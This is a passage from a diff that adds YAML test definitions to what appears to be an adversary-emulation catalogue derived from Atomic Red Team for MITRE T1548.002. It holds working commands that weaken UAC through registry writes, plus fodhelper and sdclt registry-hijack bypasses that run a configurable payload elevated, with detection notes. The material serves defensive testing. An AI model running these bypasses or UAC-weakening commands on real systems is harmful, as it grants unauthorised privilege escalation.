+        (eventvwr, fodhelper, ComputerDefaults, sdclt, WSReset) starting a child process.
+      false_positives: None expected; users do not override these classes.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: 593bc28e-fc88-4db0-ae04-2d8be68385f4
+    name: UAC secure desktop turned off (PromptOnSecureDesktop = 0)
+    description: Sets PromptOnSecureDesktop to 0, so UAC prompts appear on the normal desktop, where other programs
+      can interact with them.
+    source:
+      type: art
+      art_guid: 85f3a526-4cfa-4fe7-98c1-dea99be025c7
+      art_name: Disable UAC - Switch to the secure desktop when prompting for elevation via registry key
+      changes: The runner restores the exact previous value (ART sets 1); success checks the value.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+        value: PromptOnSecureDesktop
+    execute:
+      shell: powershell
+      command: |
+        Set-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System -Name PromptOnSecureDesktop -Value 0 -Type Dword -Force
+        if ((Get-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System).PromptOnSecureDesktop -ne 0) { Write-Error "the value was not changed"; exit 1 }
+    success_criteria: PromptOnSecureDesktop is 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Writes of PromptOnSecureDesktop = 0 outside Group Policy.
+      false_positives: Some remote-support tools ask for it.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: 2d303e78-b1e5-4e5b-a56e-5448f0f7d677
+    name: UAC notifications in Security Center turned off (UACDisableNotify)
+    description: Sets UACDisableNotify under HKLM\SOFTWARE\Microsoft\Security Center, so Security Center no longer
+      warns that UAC is weakened.
+    source:
+      type: art
+      art_guid: 160a7c77-b00e-4111-9e45-7c2a44eda3fd
+      art_name: Disable UAC notification via registry keys
+      changes: Marked as needing admin (it writes HKLM); the runner restores the exact previous value (ART sets 0);
+        the exit code is the success check.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Security Center
+        value: UACDisableNotify
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKLM\SOFTWARE\Microsoft\Security Center" /v UACDisableNotify /t REG_DWORD /d 1 /f
+    success_criteria: reg.exe writes UACDisableNotify and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Writes to UACDisableNotify (often together with other UAC weakening).
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: 02f7732c-8cc6-4998-b9e6-4f6f0ece8c4a
+    name: Admin consent prompt turned off with reg.exe (ConsentPromptBehaviorAdmin = 0)
+    description: Sets ConsentPromptBehaviorAdmin to 0 with reg.exe, so administrators are elevated without any prompt.
+    source:
+      type: art
+      art_guid: a768aaa2-2442-475c-8990-69cf33af0f4e
+      art_name: Disable ConsentPromptBehaviorAdmin via registry keys
+      changes: Marked as needing admin; the runner restores the exact previous value (ART sets 5, which may not be
+        what the host had); the exit code is the success check.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+        value: ConsentPromptBehaviorAdmin
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v ConsentPromptBehaviorAdmin /t REG_DWORD /d 0 /f
+    success_criteria: reg.exe sets ConsentPromptBehaviorAdmin to 0 and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Writes of ConsentPromptBehaviorAdmin = 0 outside Group Policy.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: 038b48ae-a4d0-4fe8-ab76-be621dda0411
+    name: UAC bypass through a ProgID CurVer redirect (fodhelper)
+    description: Creates a fake ProgID (.pwn) with an open command and points ms-settings' CurVer at it, so fodhelper.exe
+      follows the redirect and runs the payload elevated. This avoids writing the well-watched ms-settings\shell\open\command
+      key.
+    source:
+      type: art
+      art_guid: b6f4645c-34ea-4c7c-98f2-d5a2747efb08
+      art_name: UAC bypassed by Utilizing ProgIDs registry.
+      changes: The runner records the hijacked registry values and restores exactly what was there (ART deletes the
+        keys); the payload writes a marker file instead of opening an elevated window, so success means the bypass
+        really ran code; a build where the bypass is fixed is reported as a failure; ART's cleanup removes the values
+        but leaves the keys it created.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload_command:
+        description: Command the bypass runs elevated. The default writes a marker file so success can be checked.
+        type: string
+        default: C:\Windows\System32\cmd.exe /c echo SimTest> C:\Users\Public\simtest-uac-marker.txt
+    registry:
+      - key: HKCU\Software\Classes\.pwn\Shell\Open\command
+        value: ''
+      - key: HKCU\Software\Classes\ms-settings\CurVer
+        value: ''
+    execute:
+      shell: cmd
+      command: |
+        del /q "C:\Users\Public\simtest-uac-marker.txt" >nul 2>&1
+        reg add "HKEY_CURRENT_USER\Software\Classes\.pwn\Shell\Open\command" /ve /d "#{payload_command}" /f || exit /b 1
+        reg add "HKEY_CURRENT_USER\Software\Classes\ms-settings\CurVer" /ve /d ".pwn" /f || exit /b 1
+        start "" fodhelper.exe
+        for /l %%i in (1,1,15) do if not exist "C:\Users\Public\simtest-uac-marker.txt" ping -n 2 127.0.0.1 >nul
+        if not exist "C:\Users\Public\simtest-uac-marker.txt" (echo the payload did not run: this bypass did not work on this build or was blocked 1>&2 & exit /b 1)
+    success_criteria: 'The bypass runs the payload elevated: the marker file appears within 15 seconds. On builds
+      where this bypass is fixed, the test fails, which shows the path is closed.'
+    cleanup:
+      shell: powershell
+      command: Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Users\Public\simtest-uac-marker.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: A CurVer value under HKCU\Software\Classes\ms-settings, or new ProgIDs with shell\open\command, followed
+        by fodhelper starting a child.
+      false_positives: None expected; users do not override these classes.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: 68a4442d-9b4b-41c6-a5d4-e75b58dc5f01
+    name: UAC bypass through the sdclt Folder hijack (Warzone/AveMaria style)
+    description: Uses reg.exe from PowerShell to hijack the current user's Folder open command (with DelegateExecute)
+      and starts sdclt.exe hidden, as the Warzone (AveMaria) RAT does.
+    source:
+      type: art
+      art_guid: 350b8e4b-520b-4673-bac2-d15aa1862128
+      art_name: Warzone/AveMaria RAT style UAC bypass
+      changes: The runner records the hijacked registry values and restores exactly what was there (ART deletes the
+        keys); the payload writes a marker file instead of opening an elevated window, so success means the bypass
+        really ran code; a build where the bypass is fixed is reported as a failure.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload_command:
+        description: Command the bypass runs elevated. The default writes a marker file so success can be checked.
+        type: string
+        default: C:\Windows\System32\cmd.exe /c echo SimTest> C:\Users\Public\simtest-uac-marker.txt
+    registry:
+      - key: HKCU\Software\Classes\Folder\shell\open\command
+        value: ''
+      - key: HKCU\Software\Classes\Folder\shell\open\command
+        value: DelegateExecute
+    execute:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+        reg add "HKCU\Software\Classes\Folder\shell\open\command" /d "#{payload_command}" /f
+        reg add HKCU\Software\Classes\Folder\shell\open\command /v "DelegateExecute" /f
+        Start-Process -FilePath "C:\Windows\System32\sdclt.exe" -WindowStyle Hidden -PassThru | Out-Null
+        for ($i = 0; $i -lt 15 -and -not (Test-Path "C:\Users\Public\simtest-uac-marker.txt"); $i++) { Start-Sleep -Seconds 1 }
+        if (-not (Test-Path "C:\Users\Public\simtest-uac-marker.txt")) { Write-Error "the payload did not run: this bypass did not work on this build (patched?) or was blocked"; exit 1 }
+    success_criteria: 'The bypass runs the payload elevated: the marker file appears within 15 seconds. On builds
+      where this bypass is fixed, the test fails, which shows the path is closed.'
+    cleanup:
+      shell: powershell
+      command: Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Users\Public\simtest-uac-marker.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to a shell\open\command key under HKCU\Software\Classes followed by an auto-elevating binary
+        (eventvwr, fodhelper, ComputerDefaults, sdclt, WSReset) starting a child process.
+      false_positives: None expected; users do not override these classes.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
